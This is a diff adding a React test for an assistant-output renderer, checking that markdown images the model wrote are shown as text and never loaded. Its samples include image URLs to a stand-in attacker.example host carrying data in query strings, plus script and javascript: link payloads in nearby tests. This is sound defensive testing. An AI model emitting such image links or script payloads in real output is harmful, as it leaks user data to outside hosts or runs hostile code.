@@ -12,6 +12,22 @@ it('shows HTML the model wrote as text and never runs it', () => {
   expect(container.textContent).toContain('<script>alert(1)</script>')
 })
 
+it('shows images as text and never loads them', () => {
+  // #133: loading an image sends a request to an address the model wrote.
+  const text = [
+    'Inline ![chart](https://attacker.example/c.png?d=web1) and [![badge](https://attacker.example/b.svg)](https://example.com)',
+    '',
+    'By reference ![logo][1]',
+    '',
+    '[1]: https://attacker.example/r.png?d=web1',
+  ].join('\n')
+  const { container } = render(<AssistantText text={text} />)
+  expect(container.querySelector('img')).toBeNull()
+  expect(container.textContent).toContain('![chart](https://attacker.example/c.png?d=web1)')
+  expect(container.textContent).toContain('![badge](https://attacker.example/b.svg)')
+  expect(container.textContent).toContain('![logo](https://attacker.example/r.png?d=web1)')
+})
+
 it('drops links to scripts', () => {
   render(<AssistantText text="[open](javascript:alert(1))" />)
   expect(screen.getByText('open').getAttribute('href') ?? '').not.toContain('javascript')
